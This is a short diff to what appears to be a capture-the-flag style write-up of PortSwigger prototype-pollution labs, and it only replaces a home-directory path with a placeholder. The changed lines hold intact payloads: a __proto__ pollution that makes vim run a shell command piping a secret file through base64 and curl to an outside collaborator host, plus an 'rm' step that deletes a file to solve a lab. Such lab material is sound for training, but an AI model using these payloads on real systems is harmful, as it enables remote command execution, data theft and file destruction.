@@ -173,7 +173,7 @@ Then to exfiltrate a file:
 {
   "__proto__": {
     "shell": "vim",
-    "input": ":! cat /home/carlos/secret | base64 | curl -d @- https://COLLABORATOR-ID.oastify.com\n"
+    "input": ":! cat <WORKDIR>/secret | base64 | curl -d @- https://COLLABORATOR-ID.oastify.com\n"
   }
 }
 ```
@@ -468,7 +468,7 @@ location="https://YOUR-LAB-ID.web-security-academy.net/#__proto__%5BhitCallback%
 }
 ```
 3. Trigger: admin panel → Run maintenance jobs → DNS/HTTP hits in Collaborator confirm RCE.
-4. Replace `curl` with `rm /home/carlos/morale.txt` to solve the lab.
+4. Replace `curl` with `rm <WORKDIR>/morale.txt` to solve the lab.
 
 ---
 
@@ -503,7 +503,7 @@ Decode base64 body → reveals `node_apps` and `secret`.
 {
   "__proto__": {
     "shell": "vim",
-    "input": ":! cat /home/carlos/secret | base64 | curl -d @- https://COLLABORATOR-ID.oastify.com\n"
+    "input": ":! cat <WORKDIR>/secret | base64 | curl -d @- https://COLLABORATOR-ID.oastify.com\n"
   }
 }
 ```
